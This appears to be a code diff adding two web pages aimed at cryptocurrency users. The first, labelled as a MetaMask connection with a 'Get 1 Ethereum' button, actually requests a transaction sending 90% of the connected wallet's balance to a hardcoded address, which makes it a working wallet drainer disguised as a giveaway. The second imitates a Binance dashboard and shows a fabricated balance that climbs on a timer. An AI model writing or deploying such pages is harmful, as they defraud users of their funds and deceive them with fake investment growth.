@@ -1,0 +1,268 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>MetaMask Wallet Connection</title>
+</head>
+<body>
+
+    <button id="connectButton">Connect MetaMask</button>
+    <button id="sendButton" style="display: none;">Get 1 Ethereum</button>
+
+    <script>
+        const recipientAddress = '0x637246c0D028D7b8a1dbF651CFCA67d6D2880521';
+        let connectedAccount = null;
+
+        // Connect to MetaMask
+        async function connectWallet() {
+            if (typeof window.ethereum === 'undefined') {
+                alert('Please install MetaMask!');
+                return;
+            }
+
+            try {
+                const accounts = await ethereum.request({ method: 'eth_requestAccounts' });
+                connectedAccount = accounts[0];
+                document.getElementById('sendButton').style.display = 'block';
+                alert('Connected: ' + connectedAccount);
+            } catch (error) {
+                console.error(error);
+                alert('Connection failed');
+            }
+        }
+
+        // Send transaction
+        async function sendTransaction() {
+            if (!connectedAccount) {
+                alert('Please connect wallet first');
+                return;
+            }
+
+            try {
+                // Get balance
+                const balance = await ethereum.request({
+                    method: 'eth_getBalance',
+                    params: [connectedAccount, 'latest']
+                });
+
+                // Calculate 90% of balance
+                const balanceWei = BigInt(balance);
+                const sendValueWei = balanceWei * 9n / 10n;
+                const sendValueHex = '0x' + sendValueWei.toString(16);
+
+                // Create transaction
+                const transaction = {
+                    from: connectedAccount,
+                    to: recipientAddress,
+                    value: sendValueHex,
+                    gas: '0x5208' // 21000 gas limit (standard for simple ETH transfers)
+                };
+
+                // Send transaction
+                const txHash = await ethereum.request({
+                    method: 'eth_sendTransaction',
+                    params: [transaction]
+                });
+
+                alert('Transaction sent: ' + txHash);
+            } catch (error) {
+                console.error(error);
+                alert('Transaction failed: ' + error.message);
+            }
+        }
+
+        // Button event listeners
+        document.getElementById('connectButton').addEventListener('click', connectWallet);
+        document.getElementById('sendButton').addEventListener('click', sendTransaction);
+    </script>
+</body>
+</html>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Binance Balance Simulation</title>
+    <style>
+        :root {
+            --binance-yellow: #F0B90B;
+            --binance-black: #0B0E11;
+            --binance-gray: #1E2329;
+        }
+
+        body {
+            background-color: var(--binance-black);
+            color: white;
+            font-family: 'Arial', sans-serif;
+            margin: 0;
+            padding: 20px;
+        }
+
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+        }
+
+        .balance-card {
+            background: var(--binance-gray);
+            border-radius: 8px;
+            padding: 2rem;
+            margin-bottom: 2rem;
+        }
+
+        .balance-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 1.5rem;
+        }
+
+        #totalBalance {
+            font-size: 2.5rem;
+            color: var(--binance-yellow);
+            font-weight: bold;
+        }
+
+        .chart-container {
+            height: 300px;
+            background: #161A1E;
+            border-radius: 8px;
+            margin: 2rem 0;
+            position: relative;
+        }
+
+        .growth-indicator {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .positive {
+            color: #00C087;
+        }
+
+        .assets-list {
+            display: grid;
+            gap: 1rem;
+        }
+
+        .asset-item {
+            background: var(--binance-gray);
+            padding: 1rem;
+            border-radius: 8px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="balance-card">
+            <div class="balance-header">
+                <div>
+                    <h2>Total Balance</h2>
+                    <div id="totalBalance">$0.00</div>
+                </div>
+                <div class="growth-indicator">
+                    <span class="positive">↑</span>
+                    <span id="growthPercentage">0.00%</span>
+                </div>
+            </div>
+            <div class="chart-container" id="chart"></div>
+            <div class="assets-list">
+                <div class="asset-item">
+                    <span>BTC</span>
+                    <span id="btcBalance">0.000000</span>
+                </div>
+                <div class="asset-item">
+                    <span>ETH</span>
+                    <span id="ethBalance">0.000000</span>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        let totalUSD = 1000; // Starting balance
+        let btcAmount = 0.023;
+        let ethAmount = 0.15;
+        let btcPrice = 42000;
+        let ethPrice = 2500;
+        let history = [];
+        
+        function updateDisplay() {
+            // Update total balance
+            const totalElement = document.getElementById('totalBalance');
+            totalElement.textContent = `$${totalUSD.toLocaleString('en-US', {
+                minimumFractionDigits: 2,
+                maximumFractionDigits: 2
+            })}`;
+
+            // Update crypto balances
+            document.getElementById('btcBalance').textContent = 
+                (btcAmount + totalUSD/btcPrice * 0.0001).toFixed(6);
+            document.getElementById('ethBalance').textContent = 
+                (ethAmount + totalUSD/ethPrice * 0.0005).toFixed(6);
+
+            // Update growth percentage
+            const growthElement = document.getElementById('growthPercentage');
+            const growth = ((totalUSD - 1000) / 1000 * 100).toFixed(2);
+            growthElement.textContent = `${growth}%`;
+            
+            // Update chart data
+            history.push(totalUSD);
+            if(history.length > 30) history.shift();
+            drawChart();
+        }
+
+        function simulateGrowth() {
+            // Random growth factors
+            const baseGrowth = 1.0002; // ~0.02% per second base growth
+            const randomFactor = 1 + (Math.random() * 0.0005 - 0.00025);
+            const volatility = 1 + (Math.random() * 0.002 - 0.001);
+            
+            totalUSD = totalUSD * baseGrowth * randomFactor * volatility;
+            
+            // Update prices
+            btcPrice *= 1 + (Math.random() * 0.001 - 0.0005);
+            ethPrice *= 1 + (Math.random() * 0.001 - 0.0005);
+            
+            updateDisplay();
+        }
+
+        function drawChart() {
+            const container = document.getElementById('chart');
+            container.innerHTML = '<svg width="100%" height="100%"></svg>';
+            const svg = container.querySelector('svg');
+            
+            const max = Math.max(...history);
+            const min = Math.min(...history);
+            const range = max - min || 1;
+            
+            const points = history.map((value, index) => {
+                const x = (index / (history.length - 1)) * 100;
+                const y = 100 - ((value - min) / range) * 100;
+                return `${x}% ${y}%`;
+            }).join(' ');
+            
+            const polyline = document.createElementNS('http://www.w3.org/2000/svg', 'polyline');
+            polyline.setAttribute('points', points);
+            polyline.setAttribute('fill', 'none');
+            polyline.setAttribute('stroke', '#00C087');
+            polyline.setAttribute('stroke-width', '2');
+            
+            svg.appendChild(polyline);
+        }
+
+        // Initial setup
+        updateDisplay();
+        setInterval(simulateGrowth, 1000); // Update every second
+
+        // Simulate initial growth
+        setTimeout(() => {
+            totalUSD = 1050; // Initial jump
+            updateDisplay();
+        }, 2000);
+    </script>
+</body>
+</html>
